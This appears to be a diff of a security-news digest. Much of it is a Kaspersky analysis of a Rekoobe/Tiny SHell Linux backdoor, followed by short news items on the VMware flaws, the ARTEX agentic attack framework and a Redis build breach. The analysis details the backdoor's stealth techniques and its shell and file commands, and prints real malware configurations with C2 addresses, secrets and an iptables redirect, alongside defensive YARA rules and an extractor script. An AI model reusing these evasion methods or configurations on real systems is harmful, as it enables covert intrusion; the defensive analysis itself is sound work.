-We can also confirm the decoding via dynamic analysis using gdb (GNU Debugger). In the figure below, we inspect the bytes in memory before and after the decoding routine:
-
-Decoded bytes in dynamic analysis
-
-Interestingly, the function FUN_004099b0 contains a procedure to identify an environment variable named “O”, whose value starts with “O”. If these two conditions are met, the artifact only prints the decoded command line and exits (probably used for debugging purposes):
-
-Check for the “O” environment variable
-
-Configuration printed by the artifact
-
-Process masquerading
-
-The artifact then checks whether the environment variable __ is set. On the first execution, the variable is absent: the malware decodes the 0x200-byte block with FUN_00409610, as described above, and calls a helper (FUN_004098ac). The helper calls the setenv("__", text) function, truncates the text at the first space, resolves /proc/self/exe with readlink(), and calls the execvp() function on that path with the truncated text as the only argument:
-
-Re-execution with a different process name
-
-In the re-executed process, the variable is present. In this case, the artifact uses its content as the command line and overwrites it with zeros, so the configuration is cleared from the process environment. The result is a process named iscsistatd, with no additional parameters or signs of execution from a specific working directory. This technique is called argument spoofing.
-
-Process listing showing only the fake name
-
-Core dumps and SELinux tampering
-
-Before accessing the configuration, the artifact calls FUN_00408298 and FUN_00407f01, responsible for disabling core dumps and changing the SELinux context, respectively.
-
-Calls to FUN_00408298 and FUN_00407f01
-
-As shown in the figures below, the first function calls getrlimit() for RLIMIT_CORE, then sets its value to 0 with setrlimit(), effectively disabling the generation of core dumps that could be useful in revealing the artifact’s behavior.
-
-Core dumps disabled with setrlimit()
-
-After that, the malware checks whether /sys/fs/selinux/enforce or /selinux/enforce is present via FUN_00407f01. If so, it opens /proc/self/attr/current, which contains the security context of the process, and writes the first of two unconfined context strings; if the write fails, it tries the second. Writing to that file asks the kernel to change the calling process’s SELinux context. If the kernel accepts the request, the process runs in an unconfined domain, where SELinux applies almost no restrictions to it.
-
-SELinux context change
-
-Daemonization and hidden tmpfs
-
-After the initial setup and argument handling, a fork() system call is made; the parent process exits and the child process calls setsid() and chdir("/"). It then closes file descriptors 0 to 1023. This is done to daemonize the process and prevent terminal output and hangs.
-
-Daemonization
-
-Immediately after closing the file descriptors, the malware calls FUN_00409e8d. This function continues only when the artifact is running as root and the kernel version does not start with 2.4. It selects a random directory inside /usr/share and creates a helper thread (FUN_0040a052), which calls FUN_00410b00. As shown in the figure below, this function calls unshare(CLONE_NEWNS) through syscall() (number 0x110), changes the mount propagation of / with the flags MS_REC and MS_SLAVE (0x84000), and mounts a tmpfs over the selected directory. The default size is 256 MB.
-
-unshare() and mount() calls
-
-The main function then formats the string /var/run/%s.lck with the program’s own name and passes it to FUN_0040fcb7.
-
-Lock socket formatting and creation
-
-This function calls the socket() system call to create an AF_UNIX socket, followed by bind() and listen(). The socket is created in the abstract namespace, so no file is left on disk. Since only one process can bind to this name, the artifact uses it as a lock to guarantee a single running instance.
-
-Creation of the AF_UNIX socket
-
-Network communication
-
-The malware then calls bind() and listen() using the address and port specified in the configuration (0.0.0.0:35895). For each connection returned by accept(), the artifact calls fork() and the new process executes the connection handler (FUN_0040e311). This function calls fork() again and the intermediate process exits.
-
-Listening socket and connection handling
-
-The connection handler function (FUN_0040e311) performs multiple operations, including key derivation for establishing an encrypted connection with the attacker. As shown in the capability analysis, the artifact uses AES and SHA-1. The key derivation is done by FUN_00402770 as shown below. It calculates the SHA-1 hash of the secret found in the configuration concatenated with a 20-byte salt that changes with every message. The first 128 bits of the result are used as the AES key, and the constants 0x36 and 0x5c are the inner and outer pads of an HMAC.
-
-Key derivation
-
-The first message of a session is validated by FUN_00403205. The artifact receives one message and compares its 16 bytes with a constant stored in the data segment at 0x6185d0: d0 43 d3 52 56 39 09 1b 40 6f 8f 6c 23 ea 77 05. If they match, it sends the same constant back to the attacker; otherwise the connection is closed. This is a clever approach: since banner grabbing or service detection on the malware’s listening port returns no results, because the artifact never sends data first and only answers a first message protected with the secret.
-
-Handshake validation
-
-The attacker must initiate communication; the malicious artifact stays in a listening state waiting for connections on the specified port. The figure below shows the main system calls performed during the initialization of the malware up to the listening state:
-
-Malware’s syscalls
-
-Supported commands
-
-After the handshake, the connection handler enters a loop that receives one byte and uses it as a command. To locate this code, we followed the references to openpty() until FUN_0040d1ed, which is called only inside a switch statement of FUN_0040e311. In the decompiled code, the switch uses the received byte minus 3, so case 0 corresponds to command 3. The screenshot and the table below show the cases and the commands supported by the artifact, respectively:
-
-Command switch
-
-Command
-
-Function
-
-Description
-
-3, 4
-
-FUN_0040a1f5
-
-Collects information about the system (kernel version, network interfaces, routing table, process IDs, and the version of the artifact)
-
-5
-
-Inside the handler
-
-Sends SIGUSR1 (user-defined signal) to a process. It is only useful in connect-back mode
-
-6
-
-Inside the handler
-
-Returns the received data (connection test)
-
-7
-
-FUN_0040b1b5
-
-Sends a file from the machine to the attacker
-
-8
-
-FUN_0040b746
-
-Receives a file from the attacker, setting its permissions and timestamps with chmod() and utime()
-
-9
-
-FUN_0040aca6
-
-Connects to another host and relays the traffic (pivoting)
-
-10
-
-FUN_0040bd4a
-
-Opens a raw socket (AF_PACKET) on a network interface, with optional promiscuous mode, to capture and inject packets
-
-11
-
-FUN_0040d1ed
-
-Executes a shell or a single command
-
-12
-
-Inside the handler
-
-Ends the session
-
-The function FUN_0040d1ed (command 11, which is case 8, since 11 − 3 = 8) is responsible for the shell. It creates a pseudo-terminal with openpty(). If the command is empty, an interactive bash shell is executed with the options --noprofile and --norc; otherwise the command is executed with /bin/sh -c. When /bin/sh is not available, /bin/busybox is used instead.
-
-Shell execution
-
-Before executing the shell, the function builds a new set of environment variables. Among them are HISTFILE=/dev/null and an empty PROMPT_COMMAND, which prevent commands from being logged.
-
-Environment variables built on the stack
-
-Similar samples and configuration extraction
-
-We found various samples in the wild with similar configurations. We developed the following Python script to identify and extract their configurations. It enables defenders to inspect suspicious files related to this Rekoobe variant and identify the target process it tries to mimic. Please note that variants found after the publication of this article may require further modifications for the script to work.
-
-#!/usr/bin/env python3 import re import sys data = open(sys.argv[1], "rb").read() found = False for m in re.finditer(rb"\x55\xaa(?=[^\x00])", data): blob = data[m.end():m.end() + 0x200] if data[m.end() + 0x200:m.end() + 0x202] != b"\x55\xaa": continue enc = blob.split(b"\x00", 1)[0] cfg = bytes(b ^ 0xAA for b in enc) if not cfg or not all(32 <= c < 127 for c in cfg): continue found = True text = cfg.decode() print(f"offset : 0x{m.start():x}") print(f"cmdline : {text}") if not found: print("no embedded config found")
-
-The following configurations were identified. Since each sample uses a unique configuration, hunting for these names alone is not a comprehensive approach:
-
-dmisp -p 443 -s 6e1e4094c9ac41f589625f590f3f2d1b -t 194.233.171.63 -d 1140
-
-rpcbin -l tcp:0.0.0.0:8958:120003feb248a00cf323b661786aa587
-
-iscsistatd -l tcp:0.0.0.0:35895:2e10ed8b541a705934f4c70e18b2a840
-
-picl -p 4040 -s a23e0bbca9fbbdf7ef89e2601138cfea
-
-/sbin/auditd -s D2jM4jKzZztE -l 49413 -X 'sleep 120 ; /sbin/iptables -t nat -I PREROUTING 1 -p tcp --sport 1007:1010 -j REDIRECT --to-port 49413 ; /sbin/iptables -I INPUT_imunify360 1 -p tcp --sport 1007:1010 --dport 49413 -j ACCEPT'
-
-nscd -c tcp:172.105.131.142:443:629cf77e0f29841d2e2ef9d093e8ec30 -d 938 -u /usr/sbin/nscd.lock
-
-rpcbind -c tcp:95.179.148.90:443:b6101b08f4014c30b18ae99d7ecff542 -d 600
-
-nsc -p 7110 -s bbb7236bbf57c2ccfab767fe1107fe15
-
-Detecting and terminating Rekoobe in your environment
-
-We developed the following YARA rule for detecting this Rekoobe variant in Linux systems. The rule relies on cleartext strings and hexadecimal patterns. In addition, it was designed to identify both files on disk and running processes.
-
-rule Rekoobe_Variant { meta: description = "Tiny SHell-derived Linux backdoor" author = "Kaspersky Global Emergency Response Team (GERT)" strings: $opt = "s:l:c:d:D:1e:E:X:TUSm:k:K:W:n:N:u:x:f:vV" ascii $fmt1 = "%64[^:]:%64[^:]:%u:%64[^:]:%u:%128[^:]" ascii $fmt2 = "%41s %41s %41s %*s %*s %*s %*s %41s %*s %*s %*s" ascii $lck = "/var/run/%s.lck" ascii $se1 = "system_u:system_r:unconfined_service_t:s0-s0:c0.c1023" ascii $se2 = "/proc/self/attr/current" ascii $glob = "/usr/share/*" ascii // constant used in the auth handshake $chal = { D0 43 D3 52 56 39 09 1B 40 6F 8F 6C 23 EA 77 05 } // unshare(CLONE_NEWNS) --> mov esi,0x20000 ; mov edi,0x110 ; mov eax,0 ; call syscall $unsh = { BE 00 00 02 00 BF 10 01 00 00 B8 00 00 00 00 E8 } // config decoder --> xor eax,0xFFFFFFAA ; mov [rdi],al $xor = { 83 F0 AA 88 07 } condition: ( // file on disk uint32(0) == 0x464C457F and filesize < 500KB and ( $opt or $chal or ( 4 of ($fmt*, $lck, $se*, $glob) and ( $unsh or $xor ) ) ) ) or ( // running process not defined filesize and $opt in (0x400000..0x600000) and ( $chal in (0x600000..0x800000) or $unsh in (0x400000..0x600000) or $xor in (0x400000..0x600000) ) ) }
-
-The rule can be used to hunt for the artifact across the infrastructure by scanning all running processes:
-
-# for pid in $(ps -e -o pid=); do yara -s <rule.yar> "$pid" 2>/dev/null; done
-
-Once a process is identified, the commands below show its information, the original malware file, and the listening port. From a DFIR perspective, consider saving a copy of /proc/<PID>/exe for later malware analysis before killing the process. Preferably, compress the copy into an archive protected with the password “infected“. Use the kill command to terminate the main process and any associated processes identified by the YARA rule:
-
-# ps aux | grep -i <process_name or PID> # ls -l /proc/<PID>/exe # netstat -nlp | grep -i <process_name> # kill -9 <PID>
-
-Since the artifact has no persistence of its own, we also recommend checking additional files modified by the threat actor to maintain persistence, and performing incident response to identify the full scope of the compromise. These include:
-
-/etc/crontab, /etc/cron.d/ and /var/spool/cron/
-
-systemd unit files (/etc/systemd/system/, /usr/lib/systemd/system, ~/.config/systemd/user/)
-
-RC scripts (/etc/rc.local, /etc/rc.d/, /etc/rc.local.d/, /etc/init.d/)
-
-Victimology and attribution
-
-Based on the characteristics of the identified artifacts, they appear to be variants of the open-source Tiny SHell backdoor and the Rekoobe malware. Rekoobe supports reverse shell and bind shell modes, file uploads and downloads, as well as command execution. It also protects C2 communication using authentication and encryption routines such as HMAC-SHA1 and AES-128, with configurations often XOR-encoded.
-
-Another characteristic of Rekoobe is disguising itself as a legitimate process. Previous versions were reported to use /bin/bash and were also deployed alongside the Syslogk Linux kernel rootkit. Rekoobe malware has also been linked to intrusions into servers and to espionage campaigns.
-
-Using public threat intelligence, we were able to identify detections of this malware in the countries shown in the chart below.
-
-Share of Rekoobe and Tiny SHell samples by country, 2025–2026 (download)
-
-Rekoobe is known to be used by APT31. However, since it is derived from open-source software, other threat actors may also use it during their attacks.
-
-Conclusion
-
-The analyzed samples show that a small and well-known code base can still be turned into a stealthy tool. The artifact does not exploit anything by itself, but it hides its configuration, its process name and arguments, and its working directory, and it responds only to someone who knows the secret. For defenders, this means that looking at process names or open ports alone is not enough. Scanning the memory of running processes with the YARA rule provided above, extracting the configuration of any sample found, and investigating how the artifact was started are the most effective ways to identify this threat.
-
-Kaspersky products detect Rekoobe and its variants with the following verdicts: HEUR:Backdoor.Linux.Rekoobe.gen, HEUR:Backdoor.Linux.TinyShell.a and HEUR:Trojan.Linux.Agent.gen.
-
-MITRE ATT&CK mapping
-
-The table below presents the MITRE ATT&CK TTPs identified for this malware.
-
-Tactic
-
-Technique
-
-Technique ID
-
-Execution
-
-Command and Scripting Interpreter: Unix Shell
-
-T1059.004
-
-Stealth
-
-Masquerading: Overwrite Process Arguments
-
-T1036.011
-
-Stealth
-
-Hide Artifacts: Ignore Process Interrupts
-
-T1564.011
-
-Stealth
-
-Obfuscated Files or Information: Encrypted/Encoded File
-
-T1027.013
-
-Stealth
-
-Deobfuscate/Decode Files or Information
-
-T1140
-
-Defense Impairment
-
-Disable or Modify Tools
-
-T1685
-
-Defense Impairment
-
-Prevent Command History Logging
-
-T1690
-
-Command and Control
-
-Encrypted Channel: Symmetric Cryptography
-
-T1573.001
-
-Command and Control
-
-Non-Standard Port
-
-T1571
-
-Exfiltration
-
-Exfiltration Over C2 Channel
-
-T1041
-
-Indicators of compromise
-
-Hashes
-
-b1862e1f31e79fa2388da314f50146761e3a7b64
-
-95cac022787ff610c593d4cf5f903e49f3e4d1da
-
-284e8a0b6b8d5bd7fd657fbe011137914ec1fb61
-
-517a4f1c197b1c757df23a57b85562dd07e13d4e
-
-3f6f9c376c6049131374aaaf2518c91db28501a8
-
-a7a1b6191ca1c39111bc6381e2c9003d38918bcf
-
-86ac9177d8cd0bd02b4a3b010a528c8f4db9d586
-
-254fb4f4ebb48d779dad37c672e26a6b9a67bbf8
-
-ebb9f634ae7fec9b4627b7d33479ea802454e661
-
-2c659f552f54428dc6bc8c7212741e897344b7a0
-
-6f01cd49c559ff36f86ddb79d1833f591f81c9ea
-
 ### [Illumio Puts Breach Containment at the Center of AI Resilience with WWT’s ARMOR](https://news.google.com/rss/articles/CBMijgJBVV95cUxQTmh0aUhzVVBSZ0l0Y1Iwa3V0VjBjdnBXRldWdkYwLWxuLUR6N2VVVm5qN2EzYUVfcnd5QnBZS015RS10VEhrVmgzUHktWHVTc0xjSzBPLTJlN2lmY1U3ZUhoaDhWdWxvWk5TbVpST0VXaDdQRl9nUE1RRHp6R09KZEVGNndsQWdHX1MtS3o4Z1NNY25yQjR1OU1fZ25weFF3N01jOXRaaTg4NzdoaTN4MmtqYTVHOVJrQjh1Q2JrQ1hHOEdXOXc5T3VnWURTMXd0QWpjeWRBaFhJZG84czlVaTFPUnZMdXVaVzdIWjM4ZmZjMHVIMVk5RlRJQVNvTzZfMmpmWlNPaG1Tc3NqMVE?oc=5)
 2026-12-18 · Google News: WWT · WWT
 Evidence: aggregator · aggregator only · no text
@@ -21184,14 +19614,6 @@ Evidence: aggregator · aggregator only · no text
 ### [Deloitte reveals hackers stole payroll data of nearly 390,000 employees](https://news.google.com/rss/articles/CBMivwFBVV95cUxNYmlkXzVvRkF1TEpaQjFyYzY4U3ZXUXY4bjNFT1Z2OUE4SlBpU3V2cmFGMlVZRFQ4UUVVWE9UOVdzM3lDNEdkXzBlRkdnMTBHMzh6OGZEc3lPRldyV2Q5OEcyTVV1Nm1iYlY1R3VhM0llaXhUV3paYW1HTHBjYzdxUjB0NEZxUERSUW4tREFtYWlnenUxY1pyQ1I0WmRCSVdaVXVwUzVySHh2Sk03V0lOTzkyS0M2dkp6Z1RDa0ZWMA?oc=5)
 2026-12-18 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
-
-### [Three critical VMware vulns allow attackers to execute code on the host](https://www.theregister.com/virtualization/2026/12/18/three-critical-vmware-vulns-allow-attackers-to-execute-code-on-the-host/5317592)
-2026-12-18 · The Register Security
-Evidence: press · 2 sources · full text
-
-> VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host
-
-VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host. CVE-2026-149556 is a 9.3-rated SVGA out-of-bounds memory access vulnerability in the company’s flagship ESX hypervisor and Cloud Foundation suite, plus the Workstation and Fusion desktop hypervisors. It’s the worst of the lot because it’s a VM escape – the worst case scenario in which an attacker with access to a guest VM can execute code on a host. The culprit is a virtual SVGA device, and the flaw is only present in VMs that have 3D graphics enabled. If exploited, a malicious actor with local administrative privileges on a virtual machine could execute code on the host. VMware has updated its software to address the issues. If it’s not possible to install that new code – VMware acknowledges that the pre-holiday timing of its advisory is “not optimal” – users can disable 3D graphics in a VM. VMware warns that doing so “requires a guest operating system reboot for every virtual machine that has 3D graphics enabled.” CVE-2026-149557 only effects Workstation and Fusion. It’s also a 9.3-rated a heap-overflow vulnerability that can facilitate to executing code on the host. The vulnerability is in the Plan 9 Filesystem Protocol, which enables communication between guest and host and is disabled by default. CVE-2026-149558 also earned a 9.3 rating and only impacts Workstation and Fusion. It’s an easier one to handle as it is only present in the VMXNET3 virtual network adapter. No other vNIC has the problem. Also on Thursday, VMware addressed CVE-2026-126533, a 9.9-rated Kubernetes flaw present in its vSphere Supervisor, Data Services Manager, vSphere Kubernetes, Cloud Foundation, vSphere Foundation and VMware Telco Cloud Platform products. The flaw is present in Kubernetes' kube-controller-manager and k8s.io/client-go tools, which expose the garbage collector's privileged service account and grant cluster-wide access across every namespace of an affected cluster and of any Kubernetes clusters it manages. VMware’s products aren’t immune to that, so the Broadcom business unit has recommended mitigation strategies that we can’t see as Virtzilla’s knowledge base articles are only accessible to those with appropriate product licenses. The Kubernetes project advises upgrading to patched versions of kube-controller-manager and k8s.io/client-go v0.37.4. At a guess, VMware offers the same advice, with some details on how to do the upgrade for its products. ®
 
 ### [How to Build a Threat Actor Profile for Your Organization](https://www.recordedfuture.com/blog/threat-actor-profiling-guide-recorded-future)
 2026-12-18 · Recorded Future · Recorded Future
@@ -21566,14 +19988,6 @@ Seven free resources, all yours.
 ### [Abbott Suffers 14M+ Data Breach & Class 1 Device Recall](https://www.darkreading.com/cyberattacks-data-breaches/abbott-14m-data-breach-class-1-device-recall)
 2026-12-17 · Dark Reading
 Evidence: press · single source · no text
-
-### [Inception joins the ARTEX hacking party](https://www.theregister.com/cyber-crime/2026/12/17/inception-joins-the-artex-hacking-party/5317534)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> ” The latter would look like an initial access broker partnership, where one group or individual finds and exploits vulnerabilities to break into corporate networks, and then...
-
-Data theft and extortion crew Inception used the agentic AI framework ARTEX in its recent attacks, according to Palo Alto Networks Unit 42 researchers. Inception is a new cybercrime group that some security researchers theorize is a rebrand of ShinyHunters, or at least includes some ex-members of that gang who haven’t been arrested. Like ShinyHunters, Inception typically uses social engineering and specifically voice-phishing to gain access to its victims’ environments. Unit 42 calls Inception a “Com-affiliated extortion brand.” The Com (short for "community") is a loosely knit network of online groups whose young members participate in a range of illicit activities including hacking, swatting, digital extortion, real-life shootings, and other physical violence. Many security researchers consider ShinyHunters to be connected to The Com. On Tuesday, the threat intelligence and incident response team said they spotted Inception using ARTEX “in a campaign targeting organizations operating across numerous industries.” This, according to researchers Reese Lewis and Matt Brady, “represents a change in the standard playbook and introduces the possibility that defenders who see ARTEX in their environment could be dealing with a Com-affiliated extortion actor.” In an interview with The Register, Brady said Unit 42 made the connection based on stolen data posted to Inception’s data leak site and also shared with the victim organization, with artifacts including user-agent strings matching ARTEX use. “In at least one investigation, we were able to confirm that ARTEX was used to obtain data that was ultimately leveraged by Inception to extort at least one victim,” Brady said, adding that Unit 42 believes the campaign extended well beyond the one victim and likely hit organizations across the healthcare, manufacturing, technology, and retail industries. The investigation remains ongoing, and at this point, the threat hunters don’t know whether the digital intruders accessed the victim’s environment via a fake IT help-desk call – as they typically do – or used the agentic framework to find and exploit vulnerabilities in the systems. “At this point, there's two logical possibilities,” Brady said. “Either the attackers associated with Inception are now leveraging agentic offensive frameworks like ARTEX to establish initial access and automate more of their attacker lifecycle than they ever have before, or they're partnering with other operators of ARTEX - I'm not aware of that occurring before.” The latter would look like an initial access broker partnership, where one group or individual finds and exploits vulnerabilities to break into corporate networks, and then sells that access to other criminals to use in their ransomware or data-theft attacks. “If the Inception attackers are using an AOF like ARTEX, it's a massive deviation in their playbook that we've observed for several years now, and it's one more initial access vector that organizations are going to have to guard against,” Brady said. AOF stands for agentic offensive framework, and these AI tools like ARTEX and Cairn have become massively popular with all types of miscreants – from government-backed cyberspies to script kiddies – looking to carry out autonomous intrusions as witnessed by the recent NemesIIS attacks. “There’s a lot of unskilled threat actors causing a lot of unnecessary noise using these AOFs, and they don't even know how to monetize it,” Brady said. “But for the skilled ones, it is enabling them to move at both speed and scale that we've never seen before, and that's a concerning thing. It's really a force multiplier for the ones that actually know what the heck they're doing.” ®
 
 ### [Hostile Harbor: The Phishing Kit That Takes Over Microsoft 365 Accounts in 18 Seconds](https://blog.checkpoint.com/email-security/hostile-harbor-the-phishing-kit-that-takes-over-microsoft-365-accounts-in-18-seconds/)
 2026-12-17 · Check Point Blog · Check Point
@@ -22429,174 +20843,46 @@ Finance teams, it said, should confirm changed payment details through a channel
 
 Abnormal said defenders should "follow the account and the business process rather than the brand."
 
-### [Threat landscape for industrial automation systems. Q3 2026](https://securelist.com/industrial-threat-report-q3-2026/122383/)
-2026-12-17 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
+### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
+2026-12-17 · Infosecurity Magazine
+Evidence: press · single source · full text
 
-> Overall, threat indicators in the region increased in all categories, except malicious scripts and phishing pages, worms, and malware for AutoCAD
+> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
 
-All threats
+Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
 
-In Q3 2026, the percentage of ICS computers on which malicious objects were blocked increased slightly and reached 19.17%. The figures for 2026 are still lower than in the previous four years.
+Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
 
-Percentage of ICS computers on which malicious objects were blocked, Q4 2023 – Q3 2026
+The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
 
-Regionally, the percentages ranged from 7.9% in Northern Europe to 28.0% in Africa.
+From Test Results to Build Systems
 
-Regions ranked by percentage of attacked ICS computers
+Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
 
-The percentage of ICS computers on which malicious objects were blocked decreased in the third quarter in Russia, Eastern Europe, Northern Europe and North America (Canada). Other regions saw an increase in this indicator, most notably in East Asia (by 5.37 pp) and Australia and New Zealand (by 1.53 pp).
+Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
 
-The growth in East Asia was driven by the spread of the XRed backdoor, which has the properties of self-propagating malware: viruses and worms. Overall, threat indicators in the region increased in all categories, except malicious scripts and phishing pages, worms, and malware for AutoCAD. The biggest increases were seen in spyware, denylisted internet resources, and malicious documents. The indicators for all the selected industries surveyed in this report increased in East Asia.
+The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
 
-Australia and New Zealand ranked 11th in terms of the percentage of ICS computers on which malicious objects were blocked. Rather unusually for this region, it ranked second in terms of growth. In this region, the percentage of ICS computers on which threats of all categories were blocked increased – except for denylisted internet resources, ransomware, and worms. The most notable increases were in the following categories: malicious scripts and phishing pages, spyware, and malicious documents. The percentages increased for all surveyed industries in the region, except for electric power.
+According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
 
-Selected industries
+Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
 
-Biometrics has traditionally led the ranking of industries and OT infrastructure surveyed in this report in terms of the percentage of ICS computers on which malicious objects were blocked, the figure reaching 27.6% in Q3 2026. Biometric systems are characterized by the availability of internet access, extensive email use for data exchange and approvals (e.g., granting access), and, in many cases, minimal cybersecurity controls within the organizations that use them.
+New Keys and a Review of Releases
 
-Industries ranked by percentage of ICS computers on which malicious objects were blocked
+Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
 
-Biometrics is the leader among industries in terms of email threats. Unlike in other industries, the figure for email threats in this sector exceeds that for internet threats. This sector ranks first among industries in terms of the following threat categories: malicious scripts and phishing pages, malicious documents, spyware, ransomware (tied with building automation), and worms.
+The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
 
-In Q3 2026, the figures increased in all the studied industries, except for the oil and gas industry. While there was an increase in this quarter, in the long term, all the studied industries are converging toward a decrease in the global average.
+The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
 
-Malicious objects from different categories
+It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
 
-In Q3 2026, Kaspersky security solutions blocked malware from 10,410 malware families of various categories on industrial automation systems.
+Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
 
-Over the quarter, the percentage of ICS computers on which malicious objects of the following categories were blocked mostly increased: malicious scripts and phishing pages (by 0.65 pp), spyware (by 0.41 pp), malicious documents (by 0.19 pp). The values of denylisted internet resources and worms decreased, while the values of the other categories changed insignificantly.
+Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
 
-Percentage of ICS computers on which the activity of malicious objects in various categories was blocked
-
-Denylisted internet resources
-
-Following an increase in the previous quarter, the global average percentage of ICS computers on which denylisted internet resources were blocked decreased to 3.61% in Q3 2026. In the rankings of malicious object categories by percentage of affected ICS computers, this category returned to third place.
-
-The quarterly values decreased in all regions except East Asia, Africa, and South Asia. The value increased most noticeably in East Asia (by 1.07 pp – to 3.86%). Among the selected industries in the region, the highest percentages for denylisted internet resources were in the electric power (5.76%) and engineering and ICS integration (4.47%) industries. The figures also increased the most in these industries.
-
-Malicious scripts and phishing pages (JS and HTML)
-
-Malicious scripts and phishing pages remained in first place in the threat category ranking based on the percentage of ICS computers on which the respective threats were blocked. In Q3 2026, the global average increased to 6.07%.
-
-Over the quarter, the values increased in all regions except East Asia, and Central Asia and the South Caucasus. The figure increased the most in Africa – by 1.70 pp – reaching 10.08% and becoming the third highest in the last three years.
-
-In Africa, the percentage of ICS computers on which malicious scripts and phishing pages were blocked increased in all selected industries. Building automation (13.40%) and biometrics (13.09%) had the highest values.
-
-Malicious documents (MS Office + PDF)
-
-Malicious documents came fourth in the threat category ranking by the percentage of ICS computers on which they were blocked. The global average for this category increased for the second quarter in a row and reached its maximum value in the last four quarters – 1.96%.
-
-Over the quarter, the percentage increased in all regions except Central Asia and the South Caucasus, as well as Eastern Europe. South America led the growth rate among the regions (up 0.75 pp), with the Australia and New Zealand region in second place (up 0.60 pp).
-
-In South America, the percentage reached 4.31% in Q3 2026. This is the highest value in the region since Q3 2023. It is 2.2 times higher than the global average for this category of threats.
-
-Of the selected industries in South America, biometrics (8.84%) and building automation (6.27%) had the highest percentages of ICS computers on which malicious documents were blocked.
-
-Southern Europe ranked second in the regional rankings in terms of malicious documents. The figure in the region has increased for two consecutive quarters and reached 3.90%.
-
-Among the selected industries in Southern Europe, biometrics (12.12%) and building automation (7.23%) had the highest percentages of ICS computers on which malicious documents were blocked.
-
-In Australia and New Zealand, the percentage reached 1.66%, the highest value for the region over the past four quarters.
-
-Among the selected industries in Australia and New Zealand, the figure for malicious documents increased in the building automation (by a factor of 1.9), construction, and engineering and ICS integration industries. Building automation had the highest value (3.05%). This figure is at least twice as high as in other industries.
-
-Spyware
-
-Spyware ranked second in the threat category rankings based on the percentage of ICS computers on which it was blocked. Over the quarter, the global average for this category increased to 3.71%.
-
-Over the quarter, the figure increased in all regions except Russia and Southeast Asia. The biggest growth was seen in East Asia (by 1.77 pp), South America (by 0.96 pp) and the Middle East (by 0.89 pp).
-
-In East Asia, the percentage of ICS computers on which spyware was blocked reached 6.54%. This was the highest value for the region since the beginning of 2022. Such high rates are largely due to the spread of XRed malware, which Kaspersky may also detect as Backdoor.Win32.DarkKomet. In addition to extensive remote control capabilities, this backdoor exhibits self-propagating malware (virus and worm) behavior and, accordingly, can spread across ICS networks in the form of infected files. This backdoor is often distributed via trojanized legitimate software or drivers (e.g., Synaptics.exe, Windows InstantView.exe) and is also known to be distributed through, and to perform additional downloads from, legitimate file-sharing services such as Google Drive. The version of the Trojan program that was blocked on ICS computers in East Asia (mainly in mainland China) was created in 2024. The surge was apparently triggered by users accessing infected files stored on their computers.
-
-Among the selected industries in East Asia, the active spread of this malware was noted in the electric power and engineering and ICS integration industries.
-
-The Middle East was third in the rankings of regions in terms of spyware, with a figure of 5.31%. This was the region’s highest value in the last four quarters.
-
-Among the selected industries in the region, building automation (7.99%) and biometrics (5.93%) experienced the highest rates of spyware. The values increased in all selected industries over the quarter.
-
-South America (4.38%) ranked sixth among regions in terms of the percentage of ICS computers on which spyware was blocked. This was the highest quarterly figure in the region over the past four quarters.
-
-Of the selected industries in the region, biometrics (9.46%) and building automation (6.14%) had the highest percentages of spyware. Values increased in all the selected industries over the quarter.
-
-Ransomware
-
-The percentage of ICS computers on which ransomware was blocked has increased for two consecutive quarters, reaching 0.17%. This is the highest quarterly figure in the last four quarters.
-
-In the Middle East, the percentage of ICS computers on which ransomware was blocked has increased for two consecutive quarters. In Q3 2026, the value increased 1.5-fold, reaching 0.43%. Over the past three years, the figure has been higher only in Q1 2024 (0.52%).
-
-Among the selected industries in the Middle East, the highest percentages of ICS computers on which ransomware was blocked were in building automation (0.76%) and biometrics (0.62%). Over the quarter, it increased in all industries except manufacturing, and oil and gas.
-
-In Russia, the percentage of ICS computers on which ransomware was blocked in biometrics decreased from 1.22% in the previous quarter to 0.73% in Q3 2026. Although figures decreased in all industries, they remain higher than in the region as a whole.
-
-Miners
-
-In Q3 2026, the percentage of ICS computers on which miners in the form of executable files for Windows were blocked remained unchanged at 0.48%, while the percentage of web miners slightly increased, reaching 0.17%.
-
-At the same time, the figures for miners in the form of executable files for Windows increased in most regions, most notably in East Asia (by 0.09 pp – to 0.21%). The percentage for web miners increased in all regions except North America (Canada), South Asia, and South America. The percentage increased the most – almost doubling – in Southern Europe (to 0.15%).
-
-Worms
-
